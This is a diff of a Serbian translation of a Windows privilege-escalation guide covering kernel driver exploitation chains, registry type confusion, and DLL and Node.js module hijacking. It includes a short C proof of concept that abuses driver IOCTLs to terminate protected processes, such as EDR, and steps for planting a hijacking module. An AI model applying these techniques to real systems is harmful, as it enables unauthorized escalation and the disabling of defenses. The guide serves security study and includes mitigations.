-**Pročitajte** **sledeću stranicu** da biste saznali više o zanimljivim **lokacijama za autoruns za eskalaciju privilegija**:
+**Proverite da li možete da prepišete neki zapis u registru ili binarnu datoteku koju će izvršiti drugi korisnik.**\
+**Pročitajte** **sledeću stranicu** da biste saznali više o zanimljivim **lokacijama za automatsko pokretanje koje omogućavaju eskalaciju privilegija**:
 
 
 {{#ref}}
 privilege-escalation-with-autorun-binaries.md
 {{#endref}}
 
-### Drajveri
+### <span class="translation-source-anchor" id="drivers"></span>Drajveri
 
-Potražite moguće **čudne/ranjive drajvere trećih strana**
+Potražite moguće **neobične/ranjive drajvere trećih strana**.
 
 ```bash
 driverquery
@@ -1078,7 +1078,7 @@ driverquery.exe /fo table
 driverquery /SI
 ```
 
-Ako driver izlaže primitivu za proizvoljno čitanje/pisanje u kernelu (što je često slučaj kod loše dizajniranih IOCTL rukovalaca), možete eskalirati privilegije tako što ćete direktno ukrasti SYSTEM token iz memorije kernela.<sup>[[13]](#references)</sup> Tehniku korak po korak pogledajte ovde:
+Ako drajver izlaže mogućnost proizvoljnog čitanja i pisanja u memoriji kernela (što je često kod loše projektovanih IOCTL obrađivača), možete eskalirati privilegije tako što ćete direktno iz memorije kernela preuzeti SYSTEM token.<sup>[[13]](#references)</sup> Pogledajte postupak korak po korak ovde:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
@@ -1092,15 +1092,15 @@ windows-kernel-rootkits-and-dkom.md
 kernel-mode-file-access-check-bypass.md
 {{#endref}}
 
-Povezani materijali o Windows kernel exploitation-u:
+Povezani materijali o eksploataciji Windows kernela:
 
-Za slučaj kernel-mode ring-buffer-a sa registrima za čitanje/pisanje koje može da upisuje korisnik, pogledajte [USB MIDI looped-streaming variant](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming).
+Za primer kružnog bafera u režimu kernela, sa registrima za čitanje i pisanje u koje korisnik može da upisuje, pogledajte [varijantu USB MIDI strimovanja u petlji](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming).
 
 {{#ref}}
 ../../binary-exploitation/windows-kernel-type-confusion-to-npfs-arbitrary-rw.md
 {{#endref}}
 
-Kod bugova sa race condition-om, gde ranjivi poziv otvara putanju u Object Manager-u koju kontroliše napadač, namerno usporavanje pretrage (korišćenjem komponenti maksimalne dužine ili dubokih lanaca direktorijuma) može produžiti vremenski prozor sa mikrosekundi na desetine mikrosekundi:
+Kod grešaka sa uslovima trke, kada ranjivi poziv otvara putanju Object Manager-a koju kontroliše napadač, namerno usporavanje razrešavanja putanje (korišćenjem komponenti maksimalne dužine ili dubokih lanaca direktorijuma) može produžiti vremenski prozor sa nekoliko mikrosekundi na desetine mikrosekundi:
 
 {{#ref}}
 kernel-race-condition-object-manager-slowdown.md
@@ -1114,19 +1114,19 @@ kernel-race-condition-object-manager-slowdown.md
 ../../binary-exploitation/windows-kernel-exploitation/usb-midi-packet-size-pool-overflow.md
 {{#endref}}
 
-#### UAF-ovi u cancel-safe queue-u, otkrivanje paged-pool-a i I/O ring pivot-i
+#### <span class="translation-source-anchor" id="uaf-ovi-u-cancel-safe-queue-u-otkrivanje-paged-pool-a-i-io-ring-pivot-i"></span><span class="translation-source-anchor" id="cancel-safe-queue-uafs-paged-pool-disclosures-and-io-ring-pivots"></span>UAF greške u cancel-safe redovima, otkrivanje podataka iz paged-pool memorije i prelazak na I/O ring
 
-Neki Windows kernel LPE lanci mogu se sastaviti od dva zasebno slaba buga: **race condition-a u životnom ciklusu cancel-safe queue-a** koji oslobađa zahtev/CBD dok je zaključavanje reda i dalje aktivno, i otkrivanja **zaključavanje se otpušta pre kopiranja** koje otkriva oslobođenu paged-pool alokaciju tokom `RtlCopyToUser`.<sup>[[29]](#references)</sup>
+Neki lanci za lokalnu eskalaciju privilegija u Windows kernelu mogu se izgraditi od dve pojedinačno slabe greške: **trke u životnom ciklusu cancel-safe reda** koja oslobađa zahtev/CBD dok je zaključavanje reda još aktivno i **otkrivanja podataka usled otpuštanja zaključavanja pre kopiranja** koje tokom `RtlCopyToUser` otkriva sadržaj oslobođene paged-pool alokacije.<sup>[[29]](#references)</sup>
 
-Beleške za audit i exploitation:
+Napomene za reviziju i eksploataciju:
 
-- **Oslobađanje pod zaključavanjem + naknadno otkazivanje**: potražite putanju uspeha koja radi **Acquire -> CompleteRequest/free -> Release**, dok putanja otkazivanja radi **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo**. Ako putanja uspeha stigne do `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` pre otpuštanja CBDQ/CSQ zaključavanja, nit blokirana u `NtCancelIoFileEx -> IopCsqCancelRoutine` može kasnije da nastavi i prosledi oslobođeni `PFLT_CALLBACK_DATA` nazad u callback driver-a za uklanjanje.
-- **Ponovo zauzmite oslobođeni queue objekat** alokacijom paged-pool-a iste veličine koju kontroliše napadač. `NPFS` Data Queue Entries su korisni jer se sadržaj i veličina mogu kontrolisati, a kasnije se mogu ispitati pomoću pipe read/peek operacija. Ako oslobođeni objekat sadrži list links, prepišite ih **cikličnom listom lažnih request čvorova u korisničkoj memoriji**, kako bi driver više puta obrađivao strukture zahteva koje definiše napadač, umesto da se zaustavi na originalnoj glavi liste.
-- **Unapredite predvidivo pisanje**: ako lažni zahtev preusmeri ugnježdeni context pointer koji se koristi za bookkeeping zapise (timestamps / QPC / susedna refcount polja), možda ćete dobiti kernel write čiju adresu možete kontrolisati, ali ne i vrednost. U tom slučaju, ciljajte polje **length/size** objekta iz pool spray-a umesto konačnog code/data pointer-a, pa zatim ispitujte spray dok korumpirani objekat ne omogući **out-of-bounds čitanje iz paged-pool-a**.
-- **Obrazac otkrivanja podložan race condition-u**: svaki syscall koji radi `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` dobar je kandidat. Pouzdanost se poboljšava kada napadač može da poveća bafer koji se kopira (na primer, dodavanjem mnogo list/resource unosa koji povećavaju konačnu veličinu alokacije serializer-a), jer duže kopiranje produžava vremenski prozor za zamenu, a da pritom ne mora nužno da sruši sistem.
-- **Ciljevi za dopunu sa mnogo pointer-a**: Windows **I/O ring** nizovi registrovanih bafera odlični su ciljevi za otkrivanje, jer je njihova veličina u paged-pool-u pod kontrolom napadača (`8 * regBufferCnt`), a svaki element je kernel pointer ka `_IOP_MC_BUFFER_ENTRY`. Otkrijte jedan od ovih nizova, pronađite okolni `IORING_OBJECT`, pa zatim korumpirajte **`RegBuffers`** i **`RegBuffersCount`** kako bi naredne I/O ring operacije koristile falsifikovane unose i omogućile proizvoljno čitanje/pisanje u kernelu. Ako je jedino dostupno pisanje ono koje daje stabilan bajt (na primer, iz `KUSER_SHARED_DATA+0x14`), upotrebite **preklapajuća neporavnata pisanja** da sastavite ponavljajući korisnički pointer kao što je `0x0101010101010101`, mapirajte ga pomoću `VirtualAlloc` i tamo smestite falsifikovani niz registrovanih bafera.<sup>[[30]](#references)</sup>
+- **Oslobađanje pod zaključavanjem + naknadno otkazivanje**: potražite putanju uspešnog izvršavanja koja radi **Acquire -> CompleteRequest/free -> Release**, dok putanja otkazivanja radi **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo**. Ako putanja uspešnog izvršavanja stigne do `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` pre otpuštanja CBDQ/CSQ zaključavanja, nit blokirana u `NtCancelIoFileEx -> IopCsqCancelRoutine` može kasnije da nastavi izvršavanje i prosledi oslobođeni `PFLT_CALLBACK_DATA` povratnoj funkciji drajvera za uklanjanje.
+- **Ponovo zauzmite oslobođeni objekat reda** paged-pool alokacijom iste veličine koju kontroliše napadač. `NPFS` Data Queue Entries su korisni jer se njihov sadržaj i veličina mogu kontrolisati, a kasnije ih možete ispitivati operacijama čitanja i zavirivanja u pipe. Ako oslobođeni objekat sadrži ugrađene veze liste, prepišite ih **cikličnom listom lažnih čvorova zahteva u korisničkoj memoriji** kako bi drajver iznova obrađivao strukture zahteva koje je definisao napadač, umesto da se zaustavi na prvobitnoj glavi liste.
+- **Unapredite predvidljiv upis**: ako lažni zahtev preusmeri pokazivač na ugnježđeni kontekst koji se koristi za upise pri vođenju evidencije (vremenske oznake / QPC / polja uz brojač referenci), možete dobiti **upis u kernel pri kojem kontrolišete adresu, ali ne i vrednost**. U tom slučaju ciljajte polje **dužine/veličine** nekog od raspršenih pool objekata, umesto konačnog pokazivača na kod ili podatke, pa pregledajte raspršene objekte dok oštećeni objekat ne omogući **čitanje iz paged-pool memorije van granica**.
+- **Obrazac otkrivanja podataka podložan uslovu trke**: svaki sistemski poziv koji radi `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` snažan je kandidat. Pouzdanost se poboljšava kada napadač može da poveća bafer koji se kopira (na primer, dodavanjem brojnih stavki liste ili resursa koje povećavaju konačnu veličinu alokacije serijalizatora), jer duže kopiranje proširuje vremenski prozor za zamenu bez nužnog izazivanja pada sistema.
+- **Ciljevi za ponovno popunjavanje bogati pokazivačima**: nizovi registrovanih bafera Windows **I/O ring** mehanizma odlični su ciljevi za otkrivanje podataka jer napadač kontroliše njihovu veličinu u paged-pool memoriji (`8 * regBufferCnt`), a svaki element je pokazivač kernela na `_IOP_MC_BUFFER_ENTRY`. Otkrijte sadržaj jednog od tih nizova, pronađite okolni `IORING_OBJECT`, pa oštetite **`RegBuffers`** i **`RegBuffersCount`** kako bi naredne I/O ring operacije koristile unose koje je falsifikovao napadač i omogućile proizvoljno čitanje i pisanje u memoriji kernela. Ako jedini dostupni upis daje stabilan bajt (na primer, iz `KUSER_SHARED_DATA+0x14`), koristite **preklapajuće neporavnate upise** da sastavite korisnički pokazivač od ponavljajućih bajtova, kao što je `0x0101010101010101`, mapirajte ga pomoću `VirtualAlloc` i tamo postavite falsifikovani niz registrovanih bafera.<sup>[[30]](#references)</sup>
 
-Korisni indikatori za debugging:
+Korisni pokazatelji pri otklanjanju grešaka:
 
 ```text
 NtCancelIoFileEx -> IopCsqCancelRoutine -> <driver>!RemoveIo
@@ -1135,33 +1135,33 @@ RtlCopyToUser after releasing the object lock
 ExAllocatePool2(..., 8 * regBufferCnt, 'BRrI')-style variable-sized pointer arrays
 ```
 
-Kada iz oštećenog I/O ring-a dobijete proizvoljan kernel read/write, ukradite SYSTEM token standardnim postupkom nakon dobijanja primitive:
+Kada pomoću oštećenog I/O ring-a steknete mogućnost proizvoljnog čitanja i pisanja u kernelu, preuzmite SYSTEM token koristeći standardni postupak nakon dobijanja te mogućnosti:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
 {{#endref}}
 
-#### Primitive za korupciju memorije u registry hive-ovima
+#### <span class="translation-source-anchor" id="primitive-za-korupciju-memorije-u-registry-hive-ovima"></span><span class="translation-source-anchor" id="registry-hive-memory-corruption-primitives"></span>Primitivi za oštećenje memorije registarskog hive-a
 
-Savremene ranjivosti u hive-ovima omogućavaju pripremu determinističkih rasporeda, zloupotrebu upisivih potomaka HKLM/HKU i pretvaranje korupcije metapodataka u prekoračenja kernel paged-pool-a bez prilagođenog driver-a. Ceo lanac je opisan ovde:
+Savremene ranjivosti hive-ova omogućavaju da oblikujete predvidiv raspored memorije, zloupotrebite upisive potomke HKLM/HKU i pretvorite oštećenje metapodataka u prekoračenja bafera u paged pool-u kernela bez prilagođenog drajvera. Ceo lanac je objašnjen ovde:
 
 {{#ref}}
 windows-registry-hive-exploitation.md
 {{#endref}}
 
-#### Pogrešna interpretacija tipa u direktnom režimu `RtlQueryRegistryValues` sa putanjama pod kontrolom napadača
+#### <span class="translation-source-anchor" id="pogrešna-interpretacija-tipa-u-direktnom-režimu-rtlqueryregistryvalues-sa-putanjama-pod-kontrolom-napadača"></span><span class="translation-source-anchor" id="rtlqueryregistryvalues-direct-mode-type-confusion-from-attacker-controlled-paths"></span>`RtlQueryRegistryValues` konfuzija tipova u direktnom režimu izazvana putanjama pod kontrolom napadača
 
-Neki driver-i prihvataju putanju registry-ja iz userland-a, proveravaju samo da li je to ispravan UTF-16 string, a zatim pozivaju `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` sa `RTL_QUERY_REGISTRY_DIRECT` i upisuju rezultat u skalarni tip na стаку kao što je `int readValue`. Ako nedostaje `RTL_QUERY_REGISTRY_TYPECHECK`, `EntryContext` се интерпретира према **стварном** типу registry вредности, а не типу који је програмер очекивао.
+Neki drajveri prihvataju putanju registra iz korisničkog prostora, proveravaju samo da li je to ispravan UTF-16 string, a zatim pozivaju `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` sa `RTL_QUERY_REGISTRY_DIRECT` u skalar na steku, kao što je `int readValue`. Ako `RTL_QUERY_REGISTRY_TYPECHECK` nedostaje, `EntryContext` se tumači prema **stvarnom** tipu vrednosti registra, a ne prema tipu koji je programer očekivao.
 
-Ово омогућава две корисне primitive:<sup>[[24]](#references)[[25]](#references)</sup>
+To stvara dva korisna primitiva:<sup>[[24]](#references)[[25]](#references)</sup>
 
-- **Confused deputy / oracle**: апсолутна путања `\Registry\...` под контролом корисника омогућава driver-у да испитује кључеве које је изабрао нападач, открива постојање кључева преко повратних кодова/логова и понекад чита вредности којима позивалац не би могао директно да приступи.
-- **Корупција kernel меморије**: скаларно одредиште као што је `&readValue` погрешно се тумачи као `REG_QWORD`, `UNICODE_STRING` или бафер бинарних података одређене величине, у зависности од типа registry вредности.
+- **Zloupotrebljeni posrednik / orakl**: apsolutna putanja `\Registry\...` pod kontrolom korisnika omogućava drajveru da ispituje ključeve koje napadač odabere, otkriva njihovo postojanje kroz povratne kodove i logove, a ponekad i čita vrednosti kojima pozivalac ne bi mogao direktno da pristupi.
+- **Oštećenje memorije kernela**: skalarno odredište kao što je `&readValue` biva pogrešno protumačeno kao `REG_QWORD`, `UNICODE_STRING` ili binarni bafer određene veličine, u zavisnosti od tipa vrednosti registra.
 
-Практичне напомене за експлоатацију:
+Praktične napomene za eksploataciju:
 
-- **Мера ублажавања у Windows 8+**: ако упит погоди **непоуздан hive** са `RTL_QUERY_REGISTRY_DIRECT`, али без `RTL_QUERY_REGISTRY_TYPECHECK`, kernel позиваоци доживљавају пад са `KERNEL_SECURITY_CHECK_FAILURE (0x139)`. Да би рањивост остала експлоатабилна, потражите **кључеве унутар поузданих системских hive-ова у које нападач може да уписује**, уместо да постављате вредности у `HKCU`.
-- **Постављање вредности у поузданом hive-у**: користите NtObjectManager да набројите потомке `\Registry\Machine` у које може да се уписује, а затим поновите скенирање са дупликованим токеном **low-integrity** да бисте пронашли кључеве доступне из контекста sandbox-а:<sup>[[26]](#references)</sup>
+- **Ublažavanje u Windows 8+**: ako upit pristupi **nepouzdanom hive-u** sa `RTL_QUERY_REGISTRY_DIRECT`, ali bez `RTL_QUERY_REGISTRY_TYPECHECK`, pozivaoci iz kernela doživljavaju pad sa `KERNEL_SECURITY_CHECK_FAILURE (0x139)`. Da biste zadržali mogućnost eksploatacije, tražite **ključeve u pouzdanim sistemskim hive-ovima u koje napadač može da upisuje**, umesto da vrednosti pripremate pod `HKCU`.
+- **Priprema u pouzdanom hive-u**: koristite NtObjectManager da izlistate upisive potomke od `\Registry\Machine`, a zatim ponovo pokrenite skeniranje sa dupliranim tokenom **niskog nivoa integriteta** da biste pronašli ključeve dostupne iz sandbox okruženja:<sup>[[26]](#references)</sup>
 
 ```powershell
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue
@@ -1169,25 +1169,25 @@ $token = Get-NtToken -Primary -Duplicate -IntegrityLevel Low
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue -Token $token
 ```
 
-- **`REG_QWORD`**: direktan upis od 8 bajtova u 4-bajtni `int` oštećuje susedne podatke na steku i može delimično da prepiše obližnji callback/pokazivač funkcije.
-- **`REG_SZ` / `REG_EXPAND_SZ`**: direktni režim očekuje da `EntryContext` pokazuje na `UNICODE_STRING`. Ako kod prvo učita napadačev `REG_DWORD` na skalarni podatak na steku, a zatim ponovo upotrebi isti bafer za čitanje stringa, napadač kontroliše `Length`/`MaximumLength` i delimično utiče na pokazivač `Buffer`, što omogućava polukontrolisan upis u kernel.
-- **`REG_BINARY`**: za velike binarne podatke, direktni režim tretira prvi `LONG` na adresi `EntryContext` kao veličinu bafera sa predznakom. Ako prethodno čitanje `REG_DWORD` ostavi negativnu vrednost koju kontroliše napadač u ponovo upotrebljenom skalarnom podatku, sledeći upit `REG_BINARY` kopira napadačeve bajtove direktno preko susednih polja na steku. To je često najjednostavniji način da se u potpunosti prepiše pokazivač callback funkcije.
+- **`REG_QWORD`**: direktan upis 8 bajtova u 4-bajtni `int` oštećuje susedne podatke na steku i može delimično da prepiše obližnji pokazivač na callback/funkciju.
+- **`REG_SZ` / `REG_EXPAND_SZ`**: direktni režim očekuje da `EntryContext` pokazuje na `UNICODE_STRING`. Ako kod najpre učita `REG_DWORD` koji kontroliše napadač u skalarnu promenljivu na steku, a zatim ponovo upotrebi isti bafer za čitanje stringa, napadač kontroliše `Length`/`MaximumLength` i delimično utiče na pokazivač `Buffer`, čime dobija delimično kontrolisan upis u kernel.
+- **`REG_BINARY`**: za velike binarne podatke, direktni režim tumači prvi `LONG` na adresi `EntryContext` kao veličinu bafera sa predznakom. Ako prethodno čitanje `REG_DWORD` ostavi **negativnu** vrednost koju kontroliše napadač u ponovo upotrebljenoj skalarnoj promenljivoj, naredni upit `REG_BINARY` kopira bajtove koje kontroliše napadač direktno preko susednih mesta na steku, što je često najjednostavniji put do potpunog prepisivanja pokazivača na callback.
 
-Snažan obrazac za traženje: čitanja različitih tipova iz registra u istu promenljivu na steku, bez ponovne inicijalizacije. Pretražite `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, ponovo upotrebljene pokazivače `EntryContext` i putanje koda u kojima prvo čitanje iz registra određuje da li će se izvršiti drugo čitanje.
+Obrazac koji posebno vredi tražiti: **heterogena čitanja iz registra u istu promenljivu na steku bez njene ponovne inicijalizacije**. Pretražite kod za `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, ponovo upotrebljene pokazivače `EntryContext` i putanje kroz kod u kojima prvo čitanje iz registra određuje da li će doći do drugog čitanja.
 
-#### Zloupotreba nedostajućeg FILE_DEVICE_SECURE_OPEN na objektima uređaja (LPE + gašenje EDR-a)
+#### <span class="translation-source-anchor" id="zloupotreba-nedostajućeg-file_device_secure_open-na-objektima-uređaja-lpe--gašenje-edr-a"></span><span class="translation-source-anchor" id="abusing-missing-file_device_secure_open-on-device-objects-lpe--edr-kill"></span>Zloupotreba izostanka FILE_DEVICE_SECURE_OPEN na objektima uređaja (LPE + gašenje EDR-a)
 
-Neki potpisani upravljački programi trećih strana kreiraju objekat uređaja sa jakim SDDL-om pomoću IoCreateDeviceSecure, ali zaborave da postave FILE_DEVICE_SECURE_OPEN u DeviceCharacteristics. Без ове заставице, безбедни DACL се не примењује када се уређају приступа путем путање која садржи додатну компоненту, што сваком непривилегованом кориснику омогућава да добије ручку користећи путању именског простора као што је:<sup>[[14]](#references)</sup>
+Neki potpisani drajveri trećih strana kreiraju svoj objekat uređaja sa strogim SDDL-om pomoću IoCreateDeviceSecure, ali zaborave da postave FILE_DEVICE_SECURE_OPEN u DeviceCharacteristics. Bez ove zastavice, bezbednosna DACL lista se ne primenjuje kada se uređaj otvara preko putanje koja sadrži dodatnu komponentu, pa svaki korisnik bez privilegija može da dobije handle koristeći putanju u imenskom prostoru poput:<sup>[[14]](#references)</sup>
 
 - \\ .\\DeviceName\\anything
-- \\ .\\amsdk\\anyfile (из случаја из стварног света)
+- \\ .\\amsdk\\anyfile (iz stvarnog slučaja)
 
-Када корисник може да отвори уређај, привилеговани IOCTL-ови које управљачки програм излаже могу се злоупотребити за LPE и неовлашћене измене. Примери могућности уочених у пракси:
-- Враћање ручки са пуним приступом произвољним процесима (крађа токена / SYSTEM љуска путем DuplicateTokenEx/CreateProcessAsUser).
-- Неограничено читање/писање сировог диска (неовлашћене измене ван мреже, трикови за постојаност при покретању система).
-- Обустављање произвољних процеса, укључујући Protected Process/Light (PP/PPL), што омогућава гашење AV/EDR-а из корисничког режима путем кернела.
+Kada korisnik dobije pristup uređaju, privilegovani IOCTL-ovi koje drajver izlaže mogu se zloupotrebiti za LPE i neovlašćene izmene. Primeri mogućnosti zabeleženih u praksi:
+- Vraćanje handle-ova sa punim pristupom proizvoljnim procesima (krađa tokena / SYSTEM shell pomoću DuplicateTokenEx/CreateProcessAsUser).
+- Neograničeno direktno čitanje i pisanje po disku (neovlašćene izmene van aktivnog sistema, trikovi za održavanje pristupa pri pokretanju sistema).
+- Prekidanje proizvoljnih procesa, uključujući Protected Process/Light (PP/PPL), što omogućava gašenje AV/EDR-a iz korisničkog prostora preko kernela.
 
-Минимални PoC образац (кориснички режим):
+Minimalni obrazac za PoC (korisnički režim):
 ```c
 // Example based on a vulnerable antimalware driver
 #define IOCTL_REGISTER_PROCESS  0x80002010
@@ -1200,62 +1200,62 @@ DeviceIoControl(h, IOCTL_REGISTER_PROCESS,  &me,     sizeof(me),     0, 0, 0, 0)
 DeviceIoControl(h, IOCTL_TERMINATE_PROCESS, &target, sizeof(target), 0, 0, 0, 0);
 ```
 
-Ublažavanje rizika za programere
-- Uvek postavite FILE_DEVICE_SECURE_OPEN prilikom kreiranja objekata uređaja koji treba da budu ograničeni pomoću DACL-a.
+Mere zaštite za programere
+- Uvek postavite FILE_DEVICE_SECURE_OPEN pri kreiranju objekata uređaja čiji pristup treba da bude ograničen pomoću DACL-a.
 - Proverite kontekst pozivaoca za privilegovane operacije. Dodajte PP/PPL provere pre nego što dozvolite prekid procesa ili vraćanje handle-ova.
-- Ograničite IOCTL-ove (maske pristupa, METHOD_*, validacija ulaza) i razmotrite modele sa posrednikom umesto direktnih privilegija kernela.
+- Ograničite IOCTL-ove (maske pristupa, METHOD_*, validacija ulaza) i razmotrite modele sa posrednikom umesto direktnog dodeljivanja privilegija u kernelu.
 
-Ideje za detekciju za odbranu
-- Nadgledajte otvaranja sumnjivih naziva uređaja iz korisničkog režima (npr. \\ .\\amsdk*) i specifične sekvence IOCTL-ova koje ukazuju na zloupotrebu.
-- Sprovodite Microsoft-ovu listu blokiranih ranjivih drajvera (HVCI/WDAC/Smart App Control) i održavajte sopstvene liste dozvoljenih/zabranjenih stavki.
+Ideje za detekciju za timove odbrane
+- Pratite otvaranje sumnjivih naziva uređaja iz korisničkog režima (npr. \\ .\\amsdk*) i određene sekvence IOCTL-ova koje ukazuju na zloupotrebu.
+- Primenjujte Microsoft-ovu listu blokiranih ranjivih drajvera (HVCI/WDAC/Smart App Control) i održavajte sopstvene liste dozvoljenih i zabranjenih drajvera.
 
 
-## PATH DLL Hijacking
+## <span class="translation-source-anchor" id="path-dll-hijacking"></span>Otmica DLL-a preko PATH-a
 
-Ako imate **dozvole za upisivanje u fasciklu koja se nalazi u PATH-u**, možda ćete moći da otmete DLL koji učitava proces i **eskalirate privilegije**.<sup>[[2]](#references)</sup>
+Ako imate **dozvole za pisanje u fascikli koja se nalazi u PATH-u**, možda ćete moći da preuzmete kontrolu nad DLL-om koji proces učitava i **povećate privilegije**.<sup>[[2]](#references)</sup>
 
-Proverite dozvole za sve fascikle unutar PATH-a:
+Proverite dozvole svih fascikli u PATH-u:
 
 ```bash
 for %%A in ("%path:;=";"%") do ( cmd.exe /c icacls "%%~A" 2>nul | findstr /i "(F) (M) (W) :\" | findstr /i ":\\ everyone authenticated users todos %username%" && echo. )
 ```
 
-За више информација о томе како да се злоупотреби ова провера:
+Za više informacija o tome kako zloupotrebiti ovu proveru:
 
 
 {{#ref}}
 dll-hijacking/writable-sys-path-dll-hijacking-privesc.md
 {{#endref}}
 
-## Отмица резолуције модула Node.js / Electron преко `C:\node_modules`
+## <span class="translation-source-anchor" id="отмица-резолуције-модула-nodejs--electron-преко-cnode_modules"></span><span class="translation-source-anchor" id="nodejs--electron-module-resolution-hijacking-via-cnode_modules"></span>Preotimanje razrešavanja Node.js / Electron modula putem `C:\node_modules`
 
-Ово је варијанта **неконтролисане путање претраге у Windows-у** која утиче на апликације **Node.js** и **Electron** када извршавају голи import као што је `require("foo")`, а очекивани модул **недостаје**.<sup>[[20]](#references)</sup>
+Ovo je varijanta napada zasnovana na **nekontrolisanoj putanji pretrage u Windows-u** koja pogađa **Node.js** i **Electron** aplikacije kada izvrše uvoz bez navedene putanje, kao što je `require("foo")`, a očekivani modul **nedostaje**.<sup>[[20]](#references)</sup>
 
-Node разрешава пакете тако што се креће уз стабло директоријума и проверава фасцикле `node_modules` у сваком родитељском директоријуму. У Windows-у та претрага може да стигне до корена диска, па апликација покренута из `C:\Users\Administrator\project\app.js` може да проверава следеће локације:<sup>[[21]](#references)</sup>
+Node razrešava pakete tako što se penje kroz stablo direktorijuma i proverava fascikle `node_modules` u svakom nadređenom direktorijumu. U Windows-u ta pretraga može stići do korena diska, pa aplikacija pokrenuta iz `C:\Users\Administrator\project\app.js` može na kraju proveravati:<sup>[[21]](#references)</sup>
 
 1. `C:\Users\Administrator\project\node_modules\foo`
 2. `C:\Users\Administrator\node_modules\foo`
 3. `C:\Users\node_modules\foo`
 4. `C:\node_modules\foo`
 
-Ако **корисник са ниским привилегијама** може да направи `C:\node_modules`, може да постави злонамерни `foo.js` (или фасциклу пакета) и сачека да **Node/Electron процес са вишим привилегијама** разреши недостајућу зависност. Payload се извршава у безбедносном контексту процеса жртве, па ово постаје **LPE** кад год се циљ покреће као администратор, из повишеног заказаног задатка/обмотавајуће услуге или као привилегована десктоп апликација која се аутоматски покреће.
+Ako **korisnik sa niskim privilegijama** može da napravi `C:\node_modules`, može da podmetne zlonamerni `foo.js` (ili fasciklu paketa) i sačeka da **Node/Electron proces sa višim privilegijama** razreši zavisnost koja nedostaje. Korisni sadržaj izvršava se u bezbednosnom kontekstu procesa žrtve, pa to postaje **lokalna eskalacija privilegija (LPE)** kad god se cilj pokreće kao administrator, iz zakazanog zadatka sa povišenim privilegijama ili omotača servisa, ili iz privilegovane desktop aplikacije koja se automatski pokreće.
 
-Ово је нарочито често када:
+Ovo je naročito često kada:
 
-- је зависност наведена у `optionalDependencies`<sup>[[22]](#references)</sup>
-- библиотека треће стране обавија `require("foo")` у `try/catch` и наставља са радом у случају грешке
-- је пакет уклоњен из продукционих верзија, изостављен током паковања или није успео да се инсталира
-- се рањиви `require()` налази дубоко у стаблу зависности, уместо у главном коду апликације
+- zavisnost je deklarisana u `optionalDependencies`<sup>[[22]](#references)</sup>
+- biblioteka treće strane obavija `require("foo")` u `try/catch` i nastavlja rad nakon neuspeha
+- paket je uklonjen iz produkcionih verzija, izostavljen pri pakovanju ili njegova instalacija nije uspela
+- ranjivi `require()` nalazi se duboko u stablu zavisnosti, a ne u glavnom kodu aplikacije
 
-### Проналажење рањивих циљева
+### <span class="translation-source-anchor" id="проналажење-рањивих-циљева"></span><span class="translation-source-anchor" id="hunting-vulnerable-targets"></span>Pronalaženje ranjivih ciljeva
 
-Користите **Procmon** да потврдите путању резолуције:<sup>[[23]](#references)</sup>
+Koristite **Procmon** da potvrdite putanju razrešavanja:<sup>[[23]](#references)</sup>
 
-- Филтрирајте по `Process Name` = извршна датотека циља (`node.exe`, EXE датотека Electron апликације или процес омотача)
-- Филтрирајте по `Path` `contains` `node_modules`
-- Усредсредите се на `NAME NOT FOUND` и коначно успешно отварање унутар `C:\node_modules`
+- Filtrirajte po `Process Name` = ciljna izvršna datoteka (`node.exe`, EXE datoteka Electron aplikacije ili proces omotača)
+- Filtrirajte po `Path` `contains` `node_modules`
+- Usredsredite se na `NAME NOT FOUND` i poslednje uspešno otvaranje pod `C:\node_modules`
 
-Корисни обрасци за преглед кода у распакованим `.asar` датотекама или изворном коду апликације:
+Korisni obrasci za pregled koda u raspakovanim datotekama `.asar` ili izvornom kodu aplikacije:
 
 ```bash
 rg -n 'require\\("[^./]' .
@@ -1264,16 +1264,16 @@ rg -n 'optionalDependencies' .
 rg -n 'try[[:space:]]*\\{[[:space:][:print:]]*require\\(' .
 ```
 
-### Eksploatacija
+### <span class="translation-source-anchor" id="exploitation"></span>Eksploatacija
 
-1. Utvrdite **naziv paketa koji nedostaje** pomoću Procmon-a ili pregledom izvornog koda.
-2. Kreirajte osnovni direktorijum za pretragu ako već ne postoji:
+1. Identifikujte **naziv paketa koji nedostaje** pomoću Procmon-a ili pregledom izvornog koda.
+2. Napravite korenski direktorijum za pretragu ako već ne postoji:
 
 ```powershell
 mkdir C:\node_modules
 ```
 
-3. Postavite modul sa tačno očekivanim nazivom:
+3. Postavite modul sa tačno očekivanim imenom:
 
 ```javascript
 // C:\node_modules\foo.js
@@ -1283,19 +1283,19 @@ module.exports = {}
 
 4. Pokrenite aplikaciju žrtve. Ako aplikacija pokuša `require("foo")`, a legitimni modul nedostaje, Node može učitati `C:\node_modules\foo.js`.
 
-Primeri nedostajućih opcionalnih modula iz stvarnog sveta koji odgovaraju ovom obrascu uključuju `bluebird` i `utf-8-validate`, ali **tehnika** je ono što se može ponovo koristiti: pronađite bilo koji **nedostajući goli import** koji će privilegovani Windows Node/Electron proces razrešiti.
+Primeri opcionih modula koji nedostaju u stvarnim okruženjima i odgovaraju ovom obrascu uključuju `bluebird` i `utf-8-validate`, ali je **tehnika** ono što se može ponovo primeniti: pronađite bilo koji **uvoz modula po imenu bez putanje koji nedostaje** i koji će privilegovani Windows Node/Electron proces pokušati da razreši.
 
-### Ideje za otkrivanje i ojačavanje bezbednosti
+### <span class="translation-source-anchor" id="ideje-za-otkrivanje-i-ojačavanje-bezbednosti"></span><span class="translation-source-anchor" id="detection-and-hardening-ideas"></span>Ideje za otkrivanje i zaštitu
 
